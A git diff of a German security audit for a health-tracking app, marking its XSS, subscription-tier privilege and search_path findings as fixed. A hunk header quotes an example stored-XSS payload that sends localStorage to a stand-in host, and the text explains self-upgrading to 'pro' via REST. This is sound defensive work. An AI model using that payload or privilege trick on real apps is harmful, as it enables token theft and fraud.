@@ -14,7 +14,9 @@ DSCPLN speichert Trainings-, Körper- und Ernährungsdaten, also Gesundheitsdate
 
 ## Was fehlt (nach Dringlichkeit)
 
-### 🔴 1. Stored XSS durch `innerHTML` mit Nutzertexten
+### ✅ 1. Stored XSS durch `innerHTML` mit Nutzertexten
+
+> **Erledigt** in PR #59 (v5.45): `js/escape.js` mit `esc()`/`jsArg()`, Regel in `CLAUDE.md`.
 
 Im Code gibt es ~190 `innerHTML`-Zuweisungen und keinen Escape-Helfer. Beispiele:
 
@@ -36,13 +38,17 @@ Ein Übungsname wie `<img src=x onerror="fetch('https://evil.example/?t='+localS
 3. Zusätzlich serverseitig im MCP-Server Namen validieren (Länge, keine `<>`), als zweite Verteidigungslinie.
 4. Danach eine **Content-Security-Policy** setzen (siehe unten), die Inline-Event-Handler blockt.
 
-### 🔴 2. `profiles.subscription_tier` ist vom Nutzer selbst änderbar
+### ✅ 2. `profiles.subscription_tier` ist vom Nutzer selbst änderbar
+
+> **Erledigt** in PR #60, in Prod angewendet (Trigger `protect_subscription_tier`).
 
 Die Policy auf `profiles` erlaubt `for all` mit `auth.uid() = id`. Damit kann jeder eingeloggte Nutzer per REST `subscription_tier = 'pro'` setzen. Heute egal, sobald es Bezahlfunktionen gibt aber eine Lücke.
 
 **Fix:** Abrechnungsrelevante Felder in eine eigene Tabelle (z. B. `entitlements`) mit nur `select`-Policy für Nutzer; Schreiben nur per Service-Role aus einem Webhook (Stripe / App-Store-Server-Notifications). Alternativ Column-Level-Privileges: `revoke update (subscription_tier) on profiles from authenticated;`.
 
-### 🟠 3. `security definer`-Funktion ohne festen `search_path`
+### ✅ 3. `security definer`-Funktion ohne festen `search_path`
+
+> **Erledigt** in PR #60 (`search_path = ''`). Zusätzlich PR #67: Trigger-Funktionen sind nicht mehr per RPC aufrufbar (`revoke execute`), in Prod angewendet; Security-Advisor-Warnungen 0028/0029 sind weg.
 
 `public.handle_new_user()` läuft mit Owner-Rechten, aber ohne `set search_path`. Der Supabase Security Advisor meldet das.
 
@@ -86,7 +92,7 @@ Schrittweise vorgehen: erst mit `Content-Security-Policy-Report-Only` testen (nu
 ### 🟡 6. Auth-Härtung im Supabase-Dashboard
 
 - **E-Mail-Bestätigung** an (ist es, laut Signup-Text).
-- **Passwort-Mindestlänge ≥ 10** und „Leaked password protection" (HaveIBeenPwned) aktivieren.
+- **Passwort-Mindestlänge ≥ 10** und „Leaked password protection" (HaveIBeenPwned) aktivieren. *(Leaked-Password-Schutz gibt es erst ab Supabase Pro; Stand 2026-12-09 meldet der Advisor ihn noch als aus.)*
 - **Rate Limits** für Signup/Login/OTP prüfen; **CAPTCHA** (hCaptcha/Turnstile) vor dem öffentlichen Launch, sonst Spam-Accounts.
 - **Redirect-URLs** auf exakt die eigenen Domains beschränken (keine Wildcards).
 - **Eigener SMTP-Server** (z. B. Resend, Postmark): der eingebaute Supabase-Mailer ist stark limitiert und nicht für Produktion gedacht.
@@ -102,7 +108,7 @@ Schrittweise vorgehen: erst mit `Content-Security-Policy-Report-Only` testen (nu
 
 ### 🟡 8. Altlasten entfernen
 
-- Edge Function `ai-proxy` und Secret `GEMINI_API_KEY` löschen (werden nicht mehr genutzt). Jede ungenutzte, erreichbare Funktion ist Angriffsfläche.
+- [ ] Edge Function `ai-proxy` und Secret `GEMINI_API_KEY` löschen (werden nicht mehr genutzt). Jede ungenutzte, erreichbare Funktion ist Angriffsfläche. *(Stand 2026-12-09: `ai-proxy` noch aktiv.)*
 - Tabelle `ai_chats`: wird sie noch gebraucht? Wenn nicht, Daten exportieren/löschen und Sync-Mapping entfernen (Datensparsamkeit).
 
 ## Secrets: Regeln
